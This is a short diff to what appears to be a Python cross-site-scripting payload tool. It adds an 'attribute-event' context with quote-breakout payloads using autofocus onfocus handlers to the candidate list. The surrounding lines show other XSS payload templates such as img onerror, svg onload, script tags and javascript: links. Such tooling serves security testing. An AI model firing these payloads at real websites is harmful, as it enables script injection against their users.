@@ -53,6 +53,11 @@ ATTRIBUTE = Context(
      "'><img src=1 onerror={js}>", "'><svg onload={js}>", "'><script>{js}</script>"],
     _in_attr,
 )
+ATTRIBUTE_EVENT = Context(
+    "attribute-event",
+    ['" autofocus onfocus="{js}', "' autofocus onfocus='{js}"],
+    _in_attr,
+)
 HREF = Context(
     "href",
     ["javascript:{js}"],
@@ -96,8 +101,8 @@ CUSTOM_TAG = Context(
     ["<xss id=x onfocus={js} tabindex=1>"],
 )
 
-CANDIDATES = [HTML_TEXT, HREF, ATTRIBUTE, SELECT, SCRIPT_STRING, ANGULAR, EVAL, STORED,
-              SVG_ONBEGIN, SVG_ANIMATE, CUSTOM_TAG]
+CANDIDATES = [HTML_TEXT, HREF, ATTRIBUTE, ATTRIBUTE_EVENT, SELECT, SCRIPT_STRING, ANGULAR, EVAL,
+              STORED, SVG_ONBEGIN, SVG_ANIMATE, CUSTOM_TAG]
 
 
 def ranked(dom: str) -> list[Context]:
